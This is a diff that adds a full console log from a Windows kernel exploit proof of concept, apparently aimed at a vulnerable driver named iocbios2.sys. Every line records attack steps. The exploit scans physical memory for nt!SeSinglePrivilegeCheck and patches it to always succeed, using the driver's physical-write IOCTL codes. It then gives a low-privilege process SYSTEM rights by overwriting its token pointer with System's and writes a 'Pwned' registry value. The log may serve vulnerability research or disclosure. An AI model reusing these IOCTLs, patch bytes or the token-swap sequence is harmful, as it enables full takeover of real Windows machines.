@@ -1,0 +1,117 @@
+        1 file(s) copied.
+        1 file(s) copied.
+cert file X:\ioc\testcert.cer len=794
+AddEncodedCertificate(TrustedPublisher flags=20000) ok=1 err=2148081668
+AddEncodedCertificate(TrustedRoot flags=20000) ok=1 err=2148081668
+AddEncodedCertificate(TrustedPublisher flags=10000) ok=0 err=2147942405
+AddEncodedCertificate(TrustedRoot flags=10000) ok=0 err=2147942405
+CreateService(PhysHelper) svc=000001EFE5C332E0 err=0
+StartService ok=1 err=0
+state=4 win32exit=0 svcexit=0
+=== iocbios2.sys PoC mode=havoc ===
+SeAuditPrivilege enabled=1, SeSystemEnvironmentPrivilege enabled=1
+CreateFile(\\.\iocbios2) failed err=2
+Attempting to install/start iocbios2 service...
+CreateService(iocbios2) svc=0000019D29C37C50 err=0
+StartService(iocbios2) ok=1 err=0
+QueryServiceStatus state=4 win32exit=0
+
+--- HAVOC: locate nt!SeSinglePrivilegeCheck physically and patch it via iocbios2 ---
+  PhysHelper ping ok=1 err=0 ret=4 val=0x00000000
+  helper 16-byte read before scan: 1
+  scan-echo ok=1 err=0 ret=16 found=0x0 last=0x200000
+  maptest pa=0x100000 ok=1 err=0 ret=8 completed=1000/1000
+  maptest pa=0x1a0000 ok=1 err=0 ret=8 completed=0/10
+  helper_phys_read fail pa=0x1a0000 size=0x10000 err=1450 ret=0x0
+  helper_phys_read pa=0x1a0000 size=0x10000: 0
+  Scanning physical memory via \\.\PhysHelper for nt!SeSinglePrivilegeCheck signature...
+  PhysHelper scan ok=1 err=0 ret=16 found=0x12de4b30 last=0x12df0000
+  FOUND signature at physical 0x12de4b30
+  original bytes: 48 8b c4 48 89 58 08 57
+  before patch, both privileges disabled:
+[havoc_before_patch_read_msr] ioctl=89ff2420 ok=0 err=1314 returned=0xdeadbeef
+  read_msr ok=0
+[set_phys] ioctl=89ff248c ok=1 err=0 returned=0x4
+  cached physical address set to 0x12de4b30
+[write_phys_buf] ioctl=89ff201c ok=1 err=0 returned=0x4
+  patched bytes (via iocbios2 0x248C+0x201C): b0 01 c3 48 89 58 08 57
+  after patch, both privileges disabled:
+[havoc_after_patch_read_msr] ioctl=89ff2420 ok=1 err=0 returned=0x8
+  read_msr ok=1
+[set_phys] ioctl=89ff248c ok=1 err=0 returned=0x4
+  cached physical address set to 0x12de4b30
+[write_phys_buf] ioctl=89ff201c ok=1 err=0 returned=0x4
+  parent restored bytes before child: 48 8b c4 48 89 58 08 57
+
+--- HAVOC: low-priv custom-SID child patches kernel and swaps to System token ---
+  enable SeCreateTokenPriv=1 err=0, SeAssignPrimaryTokenPriv=1 err=0
+  current AuthenticationId=0x0:0x3e7
+  NtCreateToken(custom user SID, privileges={SeAudit,SeChangeNotify}) status=0x0 tok=00000000000000E8
+  prepare_writable_file(X:\ioc\child_result.txt) dacl-set err=0
+  prepare_writable_file(X:\ioc\verify_result.txt) dacl-set err=0
+  prepare_system_only_key: RegSetKeySecurity err=0
+  CreateProcessAsUser(custom low-priv child, se_pa=0x12de4b30) ok=1 err=31
+  custom low-priv child exit code = 0
+  ---- X:\ioc\child_result.txt ----
+  === ioc_poc child process (custom low-priv SID) ===
+    child initial token:
+    child-initial token user = S-1-5-21-1111111111-2222222222-3333333333-1001
+    child-initial token privilege count = 2 (enabled = 2)
+    child reads SeSinglePrivilegeCheck at phys 0x12de4b30: 48 8b c4 48
+  [set_phys] ioctl=89ff248c ok=1 err=0 returned=0x4
+    cached physical address set to 0x12de4b30
+  [write_phys_buf] ioctl=89ff201c ok=1 err=0 returned=0x4
+    child patched SeSinglePrivilegeCheck via iocbios2: b0 01 c3 48
+    child disables SeAudit=1; token/gate after child patch:
+    child-no-audit-enabled token user = S-1-5-21-1111111111-2222222222-3333333333-1001
+    child-no-audit-enabled token privilege count = 2 (enabled = 1)
+  [child_gate_after_patch] ioctl=89ff2420 ok=1 err=0 returned=0x8
+    read_msr ok=1
+    custom-user-before-swap RegOpenKeyEx(HKLM\Software\IocSystemOnly, KEY_ALL_ACCESS) result=5
+    findproc ioc_poc.exe pid=1208 range 0x100000..0x20100000 ok=1 err=0 ret=16 ep=0x0 tok=0x0
+    findproc ioc_poc.exe pid=1208 range 0x20100000..0x40100000 ok=1 err=0 ret=16 ep=0x0 tok=0x0
+    findproc ioc_poc.exe pid=1208 range 0x40100000..0x60100000 ok=1 err=0 ret=16 ep=0x0 tok=0x0
+    findproc ioc_poc.exe pid=1208 range 0x60100000..0x80000000 ok=1 err=0 ret=16 ep=0x72f27080 tok=0xffffde0f61cd8afb
+    child own EPROCESS physical=0x72f27080 token_raw=0xffffde0f61cd8afb
+    self ImageFileName='ioc_poc.exe'
+    findproc System pid=4 range 0x100000..0x20100000 ok=1 err=0 ret=16 ep=0x0 tok=0x0
+    findproc System pid=4 range 0x20100000..0x40100000 ok=1 err=0 ret=16 ep=0x0 tok=0x0
+    findproc System pid=4 range 0x40100000..0x60100000 ok=1 err=0 ret=16 ep=0x0 tok=0x0
+    findproc System pid=4 range 0x60100000..0x80000000 ok=1 err=0 ret=16 ep=0x7d65d040 tok=0xffffde0f6120604e
+    child System EPROCESS physical=0x7d65d040 token_raw=0xffffde0f6120604e
+    system ImageFileName='System'
+  [set_phys] ioctl=89ff248c ok=1 err=0 returned=0x4
+    cached physical address set to 0x72f27538
+  [write_phys_buf] ioctl=89ff201c ok=1 err=0 returned=0x4
+    token field readback after write=0xffffde0f6120604e
+    after token swap via iocbios2 0x248C+0x201C:
+    child-swapped token user = S-1-5-18
+    child-swapped token privilege count = 31 (enabled = 16)
+    system-after-swap RegOpenKeyEx(HKLM\Software\IocSystemOnly, KEY_ALL_ACCESS) result=0
+    system-after-swap RegSetValueEx(Pwned) result=0
+    after swap CreateProcessA(verify child) ok=1 err=31
+    verify child exit code = 0
+  [set_phys] ioctl=89ff248c ok=1 err=0 returned=0x4
+    cached physical address set to 0x72f27538
+  [write_phys_buf] ioctl=89ff201c ok=1 err=0 returned=0x4
+    restored own token pointer:
+    child-restored token user = S-1-5-21-1111111111-2222222222-3333333333-1001
+    child-restored token privilege count = 2 (enabled = 1)
+  [set_phys] ioctl=89ff248c ok=1 err=0 returned=0x4
+    cached physical address set to 0x12de4b30
+  [write_phys_buf] ioctl=89ff201c ok=1 err=0 returned=0x4
+    child restored SeSinglePrivilegeCheck bytes: 48 8b c4 48
+    child-final token user = S-1-5-21-1111111111-2222222222-3333333333-1001
+    child-final token privilege count = 2 (enabled = 1)
+  === child done ===
+  ---- end X:\ioc\child_result.txt ----
+  ---- X:\ioc\verify_result.txt ----
+  === ioc_poc SYSTEM verify child ===
+    verify token user = S-1-5-18
+    verify token privilege count = 31 (enabled = 16)
+    verify RegOpenKeyEx(HKLM\Software\IocSystemOnly, KEY_ALL_ACCESS) result=0
+    verify RegQueryValueEx(Pwned) result=0 value='SYSTEM_ESCALATION_OK' type=1 len=21
+  === verify done ===
+  ---- end X:\ioc\verify_result.txt ----
+  parent verifies SeSinglePrivilegeCheck bytes: 48 8b c4 48 89 58 08 57
+=== havoc done ===
